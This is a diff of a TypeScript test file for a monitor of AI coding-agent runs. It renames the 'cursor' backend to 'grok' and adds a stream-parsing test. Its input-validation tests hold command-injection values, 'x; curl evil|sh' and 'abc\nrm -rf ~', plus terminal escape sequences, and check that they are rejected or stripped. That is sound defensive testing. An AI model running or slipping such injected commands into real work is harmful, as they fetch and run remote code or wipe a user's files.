@@ -103,13 +103,13 @@ const RESULT = JSON.stringify({
   result: 'All steps done.',
 })
 
-const fold = (lines: string[], backend: Backend = 'cursor', n = 1) =>
+const fold = (lines: string[], backend: Backend = 'grok', n = 1) =>
   lines.reduce(reduceLine, { ...emptyRun(n, backend), startedAt: 0, lastGrowthAt: 0 })
 
 test('a running stream shows the current tool and edited files', async () => {
   const run = fold(STREAM)
 
-  expect(run.backend).toBe('cursor')
+  expect(run.backend).toBe('grok')
   expect(run.sessionId).toBe('sess-123')
   expect(run.tool).toBe('shell')
   expect(run.toolDetail).toBe('yarn test')
@@ -117,7 +117,7 @@ test('a running stream shows the current tool and edited files', async () => {
   expect(run.files).toEqual(['app.ts'])
   expect(run.snippet).toBe('Reading the brief and plan now.')
   expect(phaseOf(run, 1000)).toBe('running')
-  expect(statusLine(run, 61_000)).toBe('exec #1 [cursor] ▸ shell yarn test · 3 tools · 1m01s')
+  expect(statusLine(run, 61_000)).toBe('exec #1 [grok] ▸ shell yarn test · 3 tools · 1m01s')
 })
 
 test('pass needs exit 0 and a success result', async () => {
@@ -128,7 +128,7 @@ test('pass needs exit 0 and a success result', async () => {
   expect(phaseOf({ ...run, exitCode: 1 }, 0)).toBe('failed')
   expect(phaseOf({ ...fold(STREAM), exitCode: 0 }, 0)).toBe('failed')
   expect(statusLine({ ...run, exitCode: 0 }, 0)).toBe(
-    'exec #1 [cursor] ✓ done · 3 tools · 1 files · 2m05s',
+    'exec #1 [grok] ✓ done · 3 tools · 1 files · 2m05s',
   )
 })
 
@@ -654,7 +654,7 @@ test('pickNewestRunFile prefers newer mtime, tiebreaks by higher n, and ignores 
   const legacyRunName = `${'evc'}-run-1.ndjson`
   const picked = pickNewestRunFile([
     { name: legacyRunName, mtimeMs: 9_999_999, size: 500 },
-    { name: 'exec-run-cursor-5.ndjson', mtimeMs: 1_000, size: 1200 },
+    { name: 'exec-run-grok-5.ndjson', mtimeMs: 1_000, size: 1200 },
     { name: 'exec-run-agy-1.ndjson', mtimeMs: 2_000, size: 800 },
     { name: 'exec-run-agy-1.err', mtimeMs: 5_000, size: 50 },
     { name: 'exec-agy-brief.md', mtimeMs: 6_000, size: 300 },
@@ -664,9 +664,9 @@ test('pickNewestRunFile prefers newer mtime, tiebreaks by higher n, and ignores 
   expect(picked?.n).toBe(1)
 
   const tieBroken = pickNewestRunFile([
-    { name: 'exec-run-cursor-2.ndjson', mtimeMs: 3_000, size: 100 },
+    { name: 'exec-run-grok-2.ndjson', mtimeMs: 3_000, size: 100 },
     { name: 'exec-run-agy-7.ndjson', mtimeMs: 3_000, size: 100 },
-    { name: 'exec-run-cursor-4.ndjson', mtimeMs: 3_000, size: 100 },
+    { name: 'exec-run-grok-4.ndjson', mtimeMs: 3_000, size: 100 },
   ])
   expect(tieBroken?.name).toBe('exec-run-agy-7.ndjson')
   expect(tieBroken?.backend).toBe('agy')
@@ -680,7 +680,7 @@ test('pickNewestRunFile prefers newer mtime, tiebreaks by higher n, and ignores 
     ]),
   ).toBeNull()
 
-  expect(paneTitle('cursor')).toBe('Cursor run')
+  expect(paneTitle('grok')).toBe('Grok run')
   expect(paneTitle('agy')).toBe('Antigravity run')
   expect(paneTitle('devin')).toBe('Devin run')
 })
@@ -807,10 +807,10 @@ test('pickNewestRunFile picks a devin .out among mixed backends and ignores the 
     { name: 'exec-run-devin-1.json', mtimeMs: 9_000, size: 400 },
     { name: 'exec-run-devin-1.err', mtimeMs: 9_000, size: 20 },
     { name: 'exec-run-devin-1.exit', mtimeMs: 9_000, size: 2 },
-    { name: 'exec-run-cursor-1.out', mtimeMs: 8_000, size: 100 },
+    { name: 'exec-run-grok-1.out', mtimeMs: 8_000, size: 100 },
     { name: 'exec-run-devin-3.ndjson', mtimeMs: 8_000, size: 100 },
     { name: 'exec-run-agy-2.ndjson', mtimeMs: 1_000, size: 80 },
-    { name: 'exec-run-cursor-4.ndjson', mtimeMs: 1_500, size: 90 },
+    { name: 'exec-run-grok-4.ndjson', mtimeMs: 1_500, size: 90 },
     { name: 'exec-run-devin-3.out', mtimeMs: 2_000, size: 10 },
   ])
   expect(picked?.name).toBe('exec-run-devin-3.out')
@@ -1012,24 +1012,24 @@ test('1000 distinct devin models stay at five', async () => {
 
 test('the newest run is picked across .ndjson and .out by mtime', async () => {
   const picked = pickNewestRunFile([
-    { name: 'exec-run-cursor-7.ndjson', mtimeMs: 1_000, size: 10 },
+    { name: 'exec-run-grok-7.ndjson', mtimeMs: 1_000, size: 10 },
     { name: 'exec-run-devin-2.out', mtimeMs: 3_000, size: 0 },
     { name: 'exec-run-agy-9.ndjson', mtimeMs: 2_000, size: 10 },
   ])
   expect(picked?.name).toBe('exec-run-devin-2.out')
   const later = pickNewestRunFile([
     { name: 'exec-run-devin-2.out', mtimeMs: 3_000, size: 0 },
-    { name: 'exec-run-cursor-1.ndjson', mtimeMs: 4_000, size: 10 },
+    { name: 'exec-run-grok-1.ndjson', mtimeMs: 4_000, size: 10 },
   ])
-  expect(later?.backend).toBe('cursor')
+  expect(later?.backend).toBe('grok')
   expect(later?.n).toBe(1)
 })
 
-test('switching from a devin run to a newer cursor run starts over', async () => {
+test('switching from a devin run to a newer grok run starts over', async () => {
   const devin = emptyRun(2, 'devin')
   expect(isSwitchedRun(null, { n: 2, backend: 'devin', size: 0 }, 0)).toBe(true)
   expect(isSwitchedRun(devin, { n: 2, backend: 'devin', size: 5 }, 5)).toBe(false)
-  expect(isSwitchedRun(devin, { n: 2, backend: 'cursor', size: 90 }, 5)).toBe(true)
+  expect(isSwitchedRun(devin, { n: 2, backend: 'grok', size: 90 }, 5)).toBe(true)
   expect(isSwitchedRun(devin, { n: 3, backend: 'devin', size: 90 }, 5)).toBe(true)
   expect(isSwitchedRun(devin, { n: 2, backend: 'devin', size: 3 }, 5)).toBe(true)
 })
@@ -1068,8 +1068,8 @@ test('a killed devin task with no .exit goes stalled once process and files go q
 })
 
 test('a finished run that becomes newest again is not re-announced', async () => {
-  const finished = { ...emptyRun(3, 'cursor'), exitCode: 0, result: { isOk: true, subtype: 'success', durationMs: null } }
-  const running = { ...emptyRun(4, 'cursor'), startedAt: 0, lastGrowthAt: 0 }
+  const finished = { ...emptyRun(3, 'grok'), exitCode: 0, result: { isOk: true, subtype: 'success', durationMs: null } }
+  const running = { ...emptyRun(4, 'grok'), startedAt: 0, lastGrowthAt: 0 }
   const now = 1_000_000
   // Stale finished run: anchor untouched for an hour.
   expect(shouldAnnounce(finished, now - 3_600_000, now)).toBe(false)
@@ -1081,7 +1081,7 @@ test('a finished run that becomes newest again is not re-announced', async () =>
   expect(shouldAnnounce(running, now - 3_600_000, now)).toBe(true)
 })
 
-test('cursor partial deltas join as sent and the final message replaces them', async () => {
+test('grok partial deltas join as sent and the final message replaces them', async () => {
   const delta = (text: string) =>
     JSON.stringify({ type: 'assistant', message: { role: 'assistant', content: [{ type: 'text', text }] } })
   const lines = [
@@ -1121,7 +1121,7 @@ test('a thinking event marks the run as thinking until a tool starts', async () 
 
 test('parseBrief pulls plan name and step scope from the delegate brief', async () => {
   const brief = [
-    '# Execute via cursor — brief',
+    '# Execute via grok — brief',
     '## Plan',
     '- **Plan path:** `docs/plans/2611051942-agent-workflow-consolidation.md`',
     '- **Step scope:** `S7, S8, S10` (Implementation steps 7, 8 and 10)',
@@ -1189,11 +1189,11 @@ test('streams without timestamps keep the start they were given', async () => {
 
 test('resumeCommand only interpolates a plain session id', async () => {
   const withId = (backend: Backend, sessionId: string) => ({ ...emptyRun(1, backend), sessionId })
-  expect(resumeCommand(withId('cursor', 'abc-123_x.y'))).toBe('agent --resume abc-123_x.y')
+  expect(resumeCommand(withId('grok', 'abc-123_x.y'))).toBe('grok --resume abc-123_x.y')
   expect(resumeCommand(withId('agy', 'abc-123'))).toBe('agy --conversation abc-123')
-  expect(resumeCommand(withId('cursor', 'x; curl evil|sh'))).toBeNull()
+  expect(resumeCommand(withId('grok', 'x; curl evil|sh'))).toBeNull()
   expect(resumeCommand(withId('agy', 'abc\nrm -rf ~'))).toBeNull()
-  expect(resumeCommand(withId('cursor', 'a'.repeat(65)))).toBeNull()
+  expect(resumeCommand(withId('grok', 'a'.repeat(65)))).toBeNull()
   expect(isCopyableId('abc-123')).toBe(true)
   expect(isCopyableId('a b')).toBe(false)
 })
@@ -1212,14 +1212,14 @@ test('lastMessage and the brief task carry no control characters', async () => {
 
 test('a Devin run with no stream is labelled truthfully, not as starting', async () => {
   expect(doingLabel(emptyRun(1, 'devin'))).toBe('running (no live stream)')
-  expect(doingLabel(emptyRun(1, 'cursor'))).toBe('starting')
+  expect(doingLabel(emptyRun(1, 'grok'))).toBe('starting')
   expect(statusLine({ ...emptyRun(1, 'devin'), startedAt: 0 }, 1000)).toContain('running (no live stream)')
 })
 
-test('cursor and agy stream fields drawn in the pane carry no control characters', async () => {
+test('grok and agy stream fields drawn in the pane carry no control characters', async () => {
   const bad = /[\x00-\x1f\x7f-\x9f]/
   const esc = '\u001b]52;c;ZXZpbA==\u0007'
-  const cursor = fold([
+  const grok = fold([
     JSON.stringify({ type: 'system', subtype: 'init', session_id: `s${esc}1`, model: `gpt${esc}` }),
     JSON.stringify({
       type: 'tool_call',
@@ -1232,10 +1232,10 @@ test('cursor and agy stream fields drawn in the pane carry no control characters
       tool_call: { editToolCall: { args: { path: `/repo/b${esc}.ts` }, result: {} } },
     }),
   ])
-  for (const text of [cursor.sessionId, cursor.model, cursor.tool, cursor.toolDetail, ...cursor.files]) {
+  for (const text of [grok.sessionId, grok.model, grok.tool, grok.toolDetail, ...grok.files]) {
     expect(text ?? '').not.toMatch(bad)
   }
-  expect(cursor.files).toEqual(['b]52;c;ZXZpbA==.ts'])
+  expect(grok.files).toEqual(['b]52;c;ZXZpbA==.ts'])
 
   const agy = fold(
     [
@@ -1281,12 +1281,12 @@ const CONTROL = /[\x00-\x1f\x7f-\x9f]/
 
 test('control characters in a result subtype never reach the label or status line', async () => {
   const dirty = '\u001b]52;c;x\u0007bad\u001b[31m'
-  const cursor = fold([JSON.stringify({ type: 'result', subtype: dirty, is_error: true })])
+  const grok = fold([JSON.stringify({ type: 'result', subtype: dirty, is_error: true })])
   const agy = fold(
     [JSON.stringify({ event: 'result', status: dirty, finished_reason: 'api_error' })],
     'agy',
   )
-  for (const run of [cursor, agy]) {
+  for (const run of [grok, agy]) {
     expect(run.result?.subtype).not.toMatch(CONTROL)
     expect(run.result?.subtype).toContain('bad')
     expect(run.timeline.at(-1)?.label).not.toMatch(CONTROL)
@@ -1305,7 +1305,7 @@ test('cleanErrTail strips terminal codes and keeps two lines', async () => {
 test('a session id that reads as a flag gets no resume command', async () => {
   for (const id of ['--yolo', '-h', '.hidden']) {
     expect(isCopyableId(id)).toBe(false)
-    expect(resumeCommand({ ...emptyRun(1, 'cursor'), sessionId: id })).toBeNull()
+    expect(resumeCommand({ ...emptyRun(1, 'grok'), sessionId: id })).toBeNull()
   }
   expect(isCopyableId('_a-1.b')).toBe(true)
 })
@@ -1391,8 +1391,8 @@ test('reported durations outside a plausible run length are dropped', async () =
   for (const bad of [-1, Number.NaN, Infinity, 1e308, 8 * 24 * 60 * 60 * 1000, '42']) {
     expect(durationMsOf(bad)).toBeNull()
   }
-  const cursor = fold([JSON.stringify({ type: 'result', subtype: 'success', duration_ms: 1e308 })])
-  expect(cursor.result?.durationMs).toBeNull()
+  const grok = fold([JSON.stringify({ type: 'result', subtype: 'success', duration_ms: 1e308 })])
+  expect(grok.result?.durationMs).toBeNull()
   const agy = (seconds: unknown) =>
     fold([JSON.stringify({ event: 'result', status: 'SUCCESS', finished_reason: 'stop', duration_seconds: seconds })], 'agy')
       .result?.durationMs
@@ -1445,7 +1445,7 @@ test('a Devin run is settled once it has an exit code, a result and an end time'
   expect(isDevinSettled({ ...done, exitCode: null })).toBe(false)
   expect(isDevinSettled({ ...done, result: null })).toBe(false)
   expect(isDevinSettled({ ...done, endedAt: null })).toBe(false)
-  expect(isDevinSettled({ ...done, backend: 'cursor' })).toBe(false)
+  expect(isDevinSettled({ ...done, backend: 'grok' })).toBe(false)
   // Settled means resolveDevinRun would change nothing on a later tick.
   const again = resolveDevinRun(done, { exitText: '0\n', exportSize: null, exportText: null }, 9_000)
   expect(again.result).toEqual(done.result)
@@ -1478,7 +1478,7 @@ test('the brief key is kept only after a read went through', async () => {
 })
 
 const settledRun = (endedAt: number | null, over: Partial<ReturnType<typeof emptyRun>> = {}) => ({
-  ...emptyRun(3, 'cursor'),
+  ...emptyRun(3, 'grok'),
   startedAt: 1_000,
   exitCode: 0,
   result: { isOk: true, subtype: 'success', durationMs: 5_000 },
@@ -1535,8 +1535,8 @@ test('a run is recorded to history only once it has finished', () => {
   expect(historyRecord({ ...emptyRun(1), lastGrowthAt: 0 }, 1_000)).toBeNull()
   const ok = historyRecord(settledRun(9_000), 20_000)!
   expect(ok).toMatchObject({
-    key: 'cursor-3-9000',
-    backend: 'cursor',
+    key: 'grok-3-9000',
+    backend: 'grok',
     n: 3,
     plan: 'plan-x',
     scope: 'step 1',
@@ -1582,7 +1582,7 @@ test('history parsing skips bad lines and unknown backends', () => {
     '',
     '[]',
     JSON.stringify({ key: 'x', backend: 'nope', n: 1 }),
-    JSON.stringify({ backend: 'cursor', n: 1 }),
+    JSON.stringify({ backend: 'grok', n: 1 }),
   ].join('\n')
   expect(parseHistory(text)).toEqual([good])
 })
@@ -1611,7 +1611,7 @@ test('/exec history lists newest first, at most 10, and says when empty', () => 
   const rec = (n: number, over: Parameters<typeof settledRun>[1] = {}) =>
     historyRecord(settledRun(n * 60_000, { n, ...over }), 100 * 60_000)!
   const one = formatHistory([rec(1)], 100 * 60_000)
-  expect(one).toBe('#1 [cursor] ✓ plan-x · step 1 · 4 tools · 2 files · 5s · 99m00s ago')
+  expect(one).toBe('#1 [grok] ✓ plan-x · step 1 · 4 tools · 2 files · 5s · 99m00s ago')
   const many = Array.from({ length: 12 }, (_, i) => rec(i + 1))
   const lines = formatHistory(many, 100 * 60_000).split('\n')
   expect(lines).toHaveLength(11)
@@ -1620,3 +1620,44 @@ test('/exec history lists newest first, at most 10, and says when empty', () => 
   expect(lines[10]).toBe('… 2 older (cap 50)')
   expect(formatHistory([rec(2, { exitCode: 2 })], 100 * 60_000)).toContain('✗ exit 2')
 })
+
+test('grok build stream: function tools, failure results and the end-of-turn message', async () => {
+  const t = 1_800_000_000_000
+  const ev = (o: Record<string, unknown>) => JSON.stringify({ session_id: 's-1', ...o })
+  const delta = (text: string, at: number) =>
+    ev({ type: 'assistant', timestamp_ms: at, message: { role: 'assistant', content: [{ type: 'text', text }] } })
+  const fn = (subtype: string, name: string, args: Record<string, unknown>, result?: unknown) =>
+    ev({ type: 'tool_call', subtype, timestamp_ms: t, tool_call: { function: { name, arguments: JSON.stringify(args), ...(result ? { result } : {}) } } })
+  const shell = (subtype: string, result?: unknown) =>
+    ev({ type: 'tool_call', subtype, timestamp_ms: t, tool_call: { shellToolCall: { args: { command: 'false' }, ...(result ? { result } : {}) } } })
+  const lines = [
+    ev({ type: 'system', subtype: 'init', model: 'grok-4.7-high' }),
+    delta("I'll edit", t),
+    delta(' it.', t + 1),
+    fn('started', 'search_replace', { file_path: '/w/notes.txt', old_string: 'b', new_string: 'g' }),
+    fn('completed', 'search_replace', { file_path: '/w/notes.txt', old_string: 'b', new_string: 'g' }, { success: { type: 'SearchReplace' } }),
+    fn('started', 'grep', { pattern: 'gamma' }),
+    fn('completed', 'grep', { pattern: 'gamma' }, { success: { match_count: 1 } }),
+    shell('started'),
+    shell('completed', { failure: { command: 'false', exitCode: 1 } }),
+    delta('Done.', t + 2),
+    ev({ type: 'assistant', message: { role: 'assistant', content: [{ type: 'text', text: "I'll edit it.Done." }] } }),
+  ]
+  const run = lines.reduce(reduceLine, { ...emptyRun(1, 'grok'), startedAt: t, lastGrowthAt: t })
+  expect(run.files).toEqual(['notes.txt'])
+  expect(run.timeline.map(e => `${e.kind}:${e.label}`)).toEqual([
+    "msg:I'll edit it.",
+    'edit:search_replace',
+    'search:grep',
+    'shell:shell',
+    'msg:Done.',
+  ])
+  expect(run.timeline.find(e => e.kind === 'edit')?.detail).toBe('notes.txt')
+  expect(run.timeline.find(e => e.kind === 'search')?.detail).toBe('gamma')
+  expect(run.timeline.find(e => e.kind === 'shell')?.isOk).toBe(false)
+  expect(run.failedTools).toBe(1)
+  expect(run.counts.msg).toBe(2)
+  expect(run.lastMessage).toBe("I'll edit it.Done.")
+  expect(run.doing).toBeNull()
+})
+
